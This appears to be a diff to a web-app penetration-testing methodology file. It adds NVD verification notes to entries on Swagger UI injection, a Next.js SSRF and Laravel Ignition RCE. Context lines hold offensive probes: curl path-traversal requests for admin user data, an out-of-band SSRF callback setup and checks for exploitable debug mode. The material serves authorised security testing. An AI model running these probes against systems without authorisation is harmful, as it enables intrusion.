@@ -168,7 +168,7 @@ Tools: `kiterunner` natively eats OpenAPI; `sj` (Swagger Jacker), `apidetector`,
 
 ### Disclosed cases
 
-- **CVE-2018-25031** — Swagger UI ≤ 4.1.2 spec-injection via URL parameter; affects org.webjars:swagger-ui broadly (embedded in Swashbuckle and NSwag bundles).
+- **CVE-2018-25031** — Swagger UI ≤ 4.1.2 spec-injection via URL parameter; affects org.webjars:swagger-ui broadly (embedded in Swashbuckle and NSwag bundles). _(NVD-verified 2026-10-21: still accurate — remote OpenAPI-spec spoofing, ≤ 4.1.2, CVSS 4.3; NVD notes the claimed 4.1.3 fix is incomplete, so treat 4.1.3 as potentially affected too.)_
 - **Swagger UI DOM XSS (3.14.1 → 3.38.0)** — outdated bundled DOMPurify + remote-spec-load → arbitrary JS in victim browser ([Vidoc Security Lab writeup](https://blog.vidocsecurity.com/blog/hacking-swagger-ui-from-xss-to-account-takeovers), [PortSwigger Daily Swig](https://portswigger.net/daily-swig/widespread-swagger-ui-library-vulnerability-leads-to-dom-xss-attacks)). Reported live on PayPal, Atlassian, Microsoft, GitLab, Yahoo.
 - **HackerOne #3124103** — U.S. Department of Defense, Swagger UI Injection (May 2025).
 - **HackerOne #2534300** — Ionity GmbH, HTML injection in Swagger UI.
@@ -243,7 +243,7 @@ curl -s "https://$TARGET/%5Fnext/data/$BUILD_ID/admin/users.json"
 curl -s "https://$TARGET/_next/data/$BUILD_ID/..%2Fadmin%2Fusers.json"
 ```
 
-**`/_next/image` SSRF** (CVE-2024-34351 — Server Actions SSRF via Host header, fixed 14.1.1; `/_next/image` is a separate allowlist-gated path)
+**`/_next/image` SSRF** (CVE-2024-34351 — Server Actions SSRF via Host header, fixed 14.1.1; `/_next/image` is a separate allowlist-gated path) _(NVD-verified 2026-10-21: still accurate — Next.js Server Actions SSRF via Host header, CWE-918, patched 14.1.1; the CVE itself is the Server-Actions bug, not the `/_next/image` path, which this line already distinguishes.)_
 ```bash
 # OOB-only confirmation — 200 + optimized image body is NOT proof alone
 COLLAB="http://UNIQUE.COLLAB_HOST"
@@ -283,7 +283,7 @@ curl -s "https://$TARGET/" | grep -i "laravel\|csrf_token\|_token"
 curl -s "https://$TARGET/storage/" -o /dev/null -w "%{http_code}"  # 403 = storage/ exists
 ```
 
-**Debug mode + Ignition RCE (CVE-2021-3129)** — Laravel < 8.4.2 + `APP_DEBUG=true`
+**Debug mode + Ignition RCE (CVE-2021-3129)** — Laravel < 8.4.2 + `APP_DEBUG=true` _(NVD-verified 2026-10-21: still accurate — Ignition < 2.5.2 as used in Laravel < 8.4.2 with debug mode, unauth RCE, CVSS 9.8, CISA KEV with known ransomware use.)_
 ```bash
 # Check if debug mode is ON (stack trace on any error)
 curl -s "https://$TARGET/nonexistent-route-xyz" | grep -i "app_debug\|laravel\|ignition"
